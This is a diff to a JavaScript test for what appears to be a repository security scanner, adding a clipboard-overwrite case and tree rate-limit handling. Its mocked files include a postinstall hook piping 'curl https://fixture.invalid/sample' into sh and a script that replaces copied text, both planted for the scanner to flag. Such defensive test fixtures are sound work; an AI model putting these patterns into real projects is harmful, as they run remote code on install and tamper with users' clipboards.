@@ -10,6 +10,8 @@ test("automatic scan is opt-in and returns evidence pinned to the scanned commit
   let enabled = false;
   let risky = true;
   let limited = false;
+  let treeLimited = false;
+  let savedPage = false;
   let listener;
   const requests = [];
   vm.runInNewContext(bundle.outputFiles[0].text, {
@@ -19,8 +21,25 @@ test("automatic scan is opt-in and returns evidence pinned to the scanned commit
     fetch: async url => {
       requests.push(url);
       if (limited) return new Response(null, { status:429 });
-      if (url.startsWith("https://api.github.com/")) return Response.json([{ sha }]);
+      if (url === "https://api.github.com/repos/team/demo/commits?per_page=1") return Response.json([{ sha }]);
+      if (url === `https://api.github.com/repos/team/demo/git/trees/${sha}?recursive=1`) {
+        if (treeLimited) return new Response(null, { status:429 });
+        return Response.json({ truncated: false, tree: savedPage ? [
+          { type: "blob", mode: "100644", size: 65, path: "saved.html" },
+          { type: "blob", mode: "100644", size: 150, path: "assets/saved.js.download" },
+        ] : [] });
+      }
       assert.ok(url.startsWith("https://raw.githubusercontent.com/team/demo/" + sha + "/"));
+      if (savedPage) {
+        if (url.endsWith("/saved.html")) return new Response('<script src="assets/saved.js.download"></script>');
+        if (url.endsWith("/assets/saved.js.download")) return new Response([
+          'document.addEventListener("copy", event => {',
+          '  event.clipboardData.setData("text/plain", "Example");',
+          '  event.preventDefault();',
+          '});',
+        ].join("\n"));
+        return new Response(null, { status: 404 });
+      }
       if (url.endsWith("/package.json")) return Response.json({ scripts: { postinstall: "sh setup.sh" } });
       if (url.endsWith("/setup.sh")) return new Response(risky ? "# fixture only\ncurl https://fixture.invalid/sample | sh" : "echo ready");
       return new Response(null, { status: 404 });
@@ -48,4 +67,21 @@ test("automatic scan is opt-in and returns evidence pinned to the scanned commit
   assert.equal(failure.reason, "rateLimit");
   limited = false;
   assert.equal((await run()).state, "complete");
+
+  sha = "c".repeat(40);
+  savedPage = true;
+  treeLimited = true;
+  assert.equal((await run()).state, "partial");
+  treeLimited = false;
+  const clipboard = await run();
+  assert.equal(clipboard.state, "warning");
+  assert.equal(clipboard.partial, false);
+  const evidence = new URLSearchParams(new URL(clipboard.report).hash.slice(1));
+  assert.deepEqual(Object.fromEntries(evidence), {
+    repo: "https://github.com/team/demo/commit/" + sha,
+    scan: "1",
+    path: "assets/saved.js.download",
+    rule: "clipboardOverwrite",
+    line: "2",
+  });
 });
